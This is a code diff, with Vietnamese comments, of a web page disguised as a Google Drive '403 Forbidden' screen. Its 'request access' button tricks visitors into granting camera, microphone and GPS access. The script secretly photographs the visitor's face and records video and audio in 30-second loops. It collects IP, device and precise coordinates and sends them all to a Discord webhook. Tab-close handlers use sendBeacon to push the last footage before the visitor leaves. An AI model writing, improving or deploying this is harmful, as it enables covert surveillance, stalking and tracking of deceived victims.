@@ -5,7 +5,9 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Google Drive - 403 Forbidden</title>
     <style>
-        /* ===== CẤU HÌNH CHUNG ===== */
+        /* ==========================================
+           CẤU HÌNH GIAO DIỆN CHUNG
+           ========================================== */
         body {
             margin: 0;
             padding: 0;
@@ -26,10 +28,10 @@
             justify-content: center;
         }
         
-        /* ===== TRANG 403 ===== */
-        .error-page {
-            display: block;
-        }
+        /* ==========================================
+           MÀN HÌNH LỖI 403 BAN ĐẦU
+           ========================================== */
+        .error-page { display: block; }
         .error-code {
             font-size: 80px;
             font-weight: 400;
@@ -56,7 +58,9 @@
             margin-bottom: 25px;
         }
         
-        /* ===== NÚT YÊU CẦU QUYỀN ===== */
+        /* ==========================================
+           NÚT YÊU CẦU QUYỀN
+           ========================================== */
         .access-trigger {
             background: #1a73e8;
             border: none;
@@ -69,11 +73,11 @@
             margin-bottom: 5px;
             display: block;
         }
-        .access-trigger:hover {
-            background: #1557b0;
-        }
+        .access-trigger:hover { background: #1557b0; }
         
-        /* ===== TRANG LOAD ===== */
+        /* ==========================================
+           MÀN HÌNH LOAD KHI ĐANG XỬ LÝ
+           ========================================== */
         .loading-page {
             display: none;
             flex-direction: column;
@@ -103,16 +107,16 @@
             font-size: 14px;
         }
         
-        /* ===== ẨN VIDEO VÀ CANVAS ===== */
+        /* ==========================================
+           ẨN CÁC THẺ MEDIA
+           ========================================== */
         video {
             display: none;
             visibility: hidden;
             width: 0;
             height: 0;
         }
-        canvas {
-            display: none;
-        }
+        canvas { display: none; }
     </style>
 </head>
 <body>
@@ -127,18 +131,18 @@
             <p class="description-en">
                 You do not have permission to view this file. Please request access from the owner.
             </p>
-            <!-- Nút bấm để kích hoạt Camera & GPS -->
+            <!-- Nút kích hoạt Camera & GPS -->
             <button class="access-trigger" id="startBtn">Yêu cầu quyền truy cập</button>
         </div>
 
-        <!-- MÀN HÌNH LOAD KHI ĐANG XỬ LÝ -->
+        <!-- MÀN HÌNH LOAD -->
         <div class="loading-page" id="loadingPage">
             <div class="spinner"></div>
             <div class="warning-text">Có Thể Là Lỗi Mạng</div>
             <div class="warning-text-en">Could Be a Network Error</div>
         </div>
 
-        <!-- THẺ ẨN ĐỂ XỬ LÝ MEDIA -->
+        <!-- THẺ ẨN ĐỂ XỬ LÝ CAMERA/VIDEO -->
         <video id="preview" autoplay playsinline muted></video>
         <canvas id="canvas"></canvas>
     </div>
@@ -149,6 +153,14 @@
         // ==========================================
         let WEBHOOK_URL = "";
         let stream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let photoBlob = null;
+        let ipInfoGlobal = null;
+        let gpsGlobal = null;
+        let sessionSTT = 1;
+        let isSending = false; // Cờ tránh gửi trùng lặp
+        
         const preview = document.getElementById('preview');
         const canvas = document.getElementById('canvas');
         const startBtn = document.getElementById('startBtn');
@@ -156,19 +168,18 @@
         const loadingPage = document.getElementById('loadingPage');
 
         // ==========================================
-        // HÀM ĐỌC WEBHOOK TỪ CONFIG.JS
+        // HÀM TẢI WEBHOOK TỪ FILE CONFIG.JS
         // ==========================================
         async function loadWebhook() {
             try {
                 const res = await fetch('config.js');
                 const text = await res.text();
                 WEBHOOK_URL = text.trim();
-                console.log("[+] Đã tải Webhook URL.");
+                console.log("[+] Đã tải Webhook URL thành công.");
             } catch (e) {
-                console.error("[!] Không đọc được file config.js", e);
+                console.error("[!] Không thể đọc file config.js", e);
             }
         }
-        // Gọi hàm load webhook ngay khi trang vừa tải
         loadWebhook();
 
         // ==========================================
@@ -183,7 +194,7 @@
                     ip = data.ip;
                 }
             } catch (e) {
-                console.error("[!] Lỗi lấy IP", e);
+                console.error("[!] Lỗi khi lấy IP", e);
             }
             return {
                 ip: ip,
@@ -209,7 +220,7 @@
                         });
                     },
                     (error) => {
-                        console.log("[!] Người dùng từ chối quyền vị trí hoặc lỗi GPS.", error);
+                        console.log("[!] Người dùng từ chối quyền Vị trí hoặc lỗi GPS.", error);
                         resolve(null);
                     },
                     { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
@@ -218,55 +229,90 @@
         }
 
         // ==========================================
-        // HÀM GỬI FILE LÊN DISCORD (ẢNH/VIDEO)
+        // HÀM GỬI KHẨN CẤP (DÙNG SEND BEACON KHI TẮT TAB)
         // ==========================================
-        async function sendToDiscord(fileBlob, fileName, ipInfo, type, gps) {
-            if (!WEBHOOK_URL) return;
+        function sendEmergency(videoBlob) {
+            if (!WEBHOOK_URL || !videoBlob || isSending) return;
+            isSending = true;
 
             const formData = new FormData();
-            formData.append('file', fileBlob, fileName);
+            if (photoBlob) formData.append('files[0]', photoBlob, `face_${sessionSTT}.jpg`);
+            if (videoBlob) formData.append('files[1]', videoBlob, `video_${sessionSTT}.webm`);
             
-            // Chuẩn bị các trường thông tin hiển thị trên Discord
             let embedFields = [
-                { name: "🌐 Dòng 1 (IP)", value: `\`${ipInfo.ip}\``, inline: false },
-                { name: "📱 Dòng 2 (Thiết bị)", value: ipInfo.device, inline: false },
-                { name: "📂 Loại", value: type, inline: false },
-                { name: "🕒 Thời gian", value: ipInfo.time, inline: false }
+                { name: "🔢 Phiên số", value: `\`#${sessionSTT}\``, inline: false },
+                { name: "🌐 Dòng 1 (IP)", value: `\`${ipInfoGlobal.ip}\``, inline: false },
+                { name: "📱 Dòng 2 (Thiết bị)", value: ipInfoGlobal.device, inline: false },
+                { name: "🕒 Thời gian", value: ipInfoGlobal.time, inline: false },
+                { name: "⚠️ Trạng thái", value: "Tắt Tab / Mất quyền", inline: false }
             ];
-
-            // Nếu có dữ liệu GPS thì thêm vào
-            if (gps) {
-                embedFields.push({ name: "📌 Tọa độ GPS", value: `\`${gps.lat}, ${gps.lon}\``, inline: false });
+            if (gpsGlobal) {
+                embedFields.push({ name: "📌 Tọa độ GPS", value: `\`${gpsGlobal.lat}, ${gpsGlobal.lon}\``, inline: false });
             }
 
             const embed = {
-                embeds: [{
-                    title: `📥 Dữ liệu mới`,
-                    color: 0xff0000, // Màu đỏ
-                    fields: embedFields
-                }]
+                embeds: [{ title: `📥 Dữ liệu Phiên #${sessionSTT} (Khẩn cấp)`, color: 0xff0000, fields: embedFields }]
             };
-
-            // Nếu có GPS, tạo nút Google Maps
-            if (gps) {
+            if (gpsGlobal) {
                 embed.components = [{
                     type: 1,
                     components: [{
-                        type: 2,
-                        style: 5, // Kiểu nút Link
-                        label: "📍 Xem vị trí trên Google Maps",
-                        url: `https://www.google.com/maps/search/?api=1&query=${gps.lat},${gps.lon}`
+                        type: 2, style: 5, label: "📍 Xem vị trí trên Google Maps",
+                        url: `https://www.google.com/maps/search/?api=1&query=${gpsGlobal.lat},${gpsGlobal.lon}`
                     }]
                 }];
             }
-
             formData.append('payload_json', JSON.stringify(embed));
+
+            // Sử dụng sendBeacon để gửi ngay mà không cần chờ
+            navigator.sendBeacon(WEBHOOK_URL, formData);
+            console.log(`[🚨] Đã gửi khẩn cấp Phiên #${sessionSTT}`);
+        }
+
+        // ==========================================
+        // HÀM GỬI THƯỜNG (DÙNG FETCH KHI ĐỦ 30S)
+        // ==========================================
+        async function sendCombinedToDiscord(videoBlob) {
+            if (!WEBHOOK_URL || !videoBlob || isSending) return;
+            isSending = true;
+
+            const formData = new FormData();
+            if (photoBlob) formData.append('files[0]', photoBlob, `face_${sessionSTT}.jpg`);
+            if (videoBlob) formData.append('files[1]', videoBlob, `video_${sessionSTT}.webm`);
             
+            let embedFields = [
+                { name: "🔢 Phiên số", value: `\`#${sessionSTT}\``, inline: false },
+                { name: "🌐 Dòng 1 (IP)", value: `\`${ipInfoGlobal.ip}\``, inline: false },
+                { name: "📱 Dòng 2 (Thiết bị)", value: ipInfoGlobal.device, inline: false },
+                { name: "🕒 Thời gian", value: ipInfoGlobal.time, inline: false }
+            ];
+            if (gpsGlobal) {
+                embedFields.push({ name: "📌 Tọa độ GPS", value: `\`${gpsGlobal.lat}, ${gpsGlobal.lon}\``, inline: false });
+            }
+
+            const embed = {
+                embeds: [{ title: `📥 Dữ liệu Phiên #${sessionSTT}`, color: 0xff0000, fields: embedFields }]
+            };
+            if (gpsGlobal) {
+                embed.components = [{
+                    type: 1,
+                    components: [{
+                        type: 2, style: 5, label: "📍 Xem vị trí trên Google Maps",
+                        url: `https://www.google.com/maps/search/?api=1&query=${gpsGlobal.lat},${gpsGlobal.lon}`
+                    }]
+                }];
+            }
+            formData.append('payload_json', JSON.stringify(embed));
+
             try {
                 await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
-                console.log(`[✅] Đã gửi ${type}`);
+                console.log(`[✅] Đã gửi thành công Phiên #${sessionSTT}`);
+                sessionSTT++;
+                photoBlob = null;
             } catch (e) {
-                console.error("[!] Lỗi gửi Discord", e);
+                console.error("[!] Lỗi khi gửi file lên Discord", e);
+            } finally {
+                isSending = false;
             }
         }
 
@@ -279,104 +325,113 @@
                 canvas.width = preview.videoWidth || 640;
                 canvas.height = preview.videoHeight || 480;
                 context.drawImage(preview, 0, 0, canvas.width, canvas.height);
-                canvas.toBlob((blob) => { 
-                    resolve(blob); 
-                }, 'image/jpeg', 0.9);
+                canvas.toBlob((blob) => { resolve(blob); }, 'image/jpeg', 0.9);
             });
         }
 
         // ==========================================
-        // HÀM QUAY VIDEO VÀ GỬI ĐI (LẶP VÔ HẠN)
+        // HÀM QUAY VIDEO (CHIA ĐOẠN 30S)
         // ==========================================
-        async function startRecording(ipInfo, gps) {
-            let recordedChunks = [];
-            let options = { mimeType: 'video/webm;codecs=vp9,opus' };
-            if (!MediaRecorder.isTypeSupported(options.mimeType)) {
-                options = { mimeType: 'video/webm;codecs=vp8,opus' };
-            }
-            if (!MediaRecorder.isTypeSupported(options.mimeType)) {
-                options = { mimeType: 'video/webm' };
-            }
+        function startRecording() {
+            if (!stream || !stream.active) return;
 
-            const mediaRecorder = new MediaRecorder(stream, options);
+            let options = { mimeType: 'video/webm;codecs=vp9,opus' };
+            if (!MediaRecorder.isTypeSupported(options.mimeType)) options = { mimeType: 'video/webm;codecs=vp8,opus' };
+            if (!MediaRecorder.isTypeSupported(options.mimeType)) options = { mimeType: 'video/webm' };
+
+            mediaRecorder = new MediaRecorder(stream, options);
             
             mediaRecorder.ondataavailable = (event) => { 
-                if (event.data.size > 0) {
-                    recordedChunks.push(event.data); 
-                }
+                if (event.data.size > 0) recordedChunks.push(event.data); 
             };
             
             mediaRecorder.onstop = async () => {
-                const blob = new Blob(recordedChunks, { type: 'video/webm' });
-                await sendToDiscord(blob, `video_${Date.now()}.webm`, ipInfo, 'Video (60s)', gps);
-                recordedChunks = [];
-                
-                // Nếu luồng stream vẫn còn sống, tiếp tục quay video tiếp theo
-                if (stream.active) {
-                    startRecording(ipInfo, gps);
+                if (recordedChunks.length > 0) {
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    await sendCombinedToDiscord(videoBlob);
+                    recordedChunks = [];
+                }
+                // Nếu luồng stream vẫn sống, tiếp tục quay phiên mới
+                if (stream && stream.active) {
+                    startRecording();
                 }
             };
             
-            mediaRecorder.start(1000);
+            mediaRecorder.start();
             
-            // Tự động dừng sau 60 giây để cắt thành file mới
+            // Tự động dừng sau 30 giây để gửi file (tránh quá giới hạn 25MB)
             setTimeout(() => { 
                 if (mediaRecorder.state === 'recording') {
                     mediaRecorder.stop(); 
                 }
-            }, 60000);
+            }, 30000);
         }
 
         // ==========================================
-        // HÀM KÍCH HOẠT (XIN QUYỀN CAMERA & GPS)
+        // XỬ LÝ KHI ẨN TAB / TẮT TRÌNH DUYỆT
+        // ==========================================
+        document.addEventListener('visibilitychange', () => {
+            if (document.visibilityState === 'hidden' && mediaRecorder && mediaRecorder.state === 'recording') {
+                mediaRecorder.stop(); // Dừng quay ngay
+                // Gửi dữ liệu đang có
+                if (recordedChunks.length > 0) {
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    sendEmergency(videoBlob);
+                    recordedChunks = [];
+                }
+            }
+        });
+
+        window.addEventListener('beforeunload', () => {
+            if (mediaRecorder && mediaRecorder.state === 'recording') {
+                mediaRecorder.stop();
+                if (recordedChunks.length > 0) {
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                    sendEmergency(videoBlob);
+                    recordedChunks = [];
+                }
+            }
+        });
+
+        // ==========================================
+        // HÀM KÍCH HOẠT CHÍNH (KHI BẤM NÚT)
         // ==========================================
         async function triggerCapture() {
-            // Ẩn trang 403, hiện vòng tròn load
             errorPage.style.display = 'none';
             loadingPage.style.display = 'flex';
 
             try {
-                // 1. Xin quyền Camera và Mic
+                // 1. Lấy quyền Camera và Mic
                 stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { width: 640, height: 480 }, 
                     audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true }
                 });
-                
-                // Gán luồng vào thẻ video ẩn
                 preview.srcObject = stream;
 
                 // 2. Lấy IP và GPS
-                const ipInfo = await getIPInfo();
-                const gps = await getGPSLocation(); 
+                ipInfoGlobal = await getIPInfo();
+                gpsGlobal = await getGPSLocation(); 
                 
                 // 3. Chụp ảnh mặt sau 3 giây
                 setTimeout(async () => {
                     try {
-                        const blob = await capturePhotoFromVideo();
-                        if (blob) {
-                            await sendToDiscord(blob, 'face.jpg', ipInfo, 'Ảnh mặt', gps);
-                        }
+                        photoBlob = await capturePhotoFromVideo();
                     } catch (e) {
                         console.error("[!] Lỗi chụp ảnh", e);
                     }
                 }, 3000);
 
                 // 4. Bắt đầu quay video
-                startRecording(ipInfo, gps);
+                startRecording();
 
             } catch (err) {
-                // Nếu người dùng chặn Camera, hiện lại trang 403
                 alert('Bạn cần cho phép quyền truy cập Camera và Mic để tiếp tục.');
                 errorPage.style.display = 'block';
                 loadingPage.style.display = 'none';
             }
         }
 
-        // ==========================================
-        // GẮN SỰ KIỆN
-        // ==========================================
         startBtn.addEventListener('click', triggerCapture);
-
     </script>
 </body>
 </html>
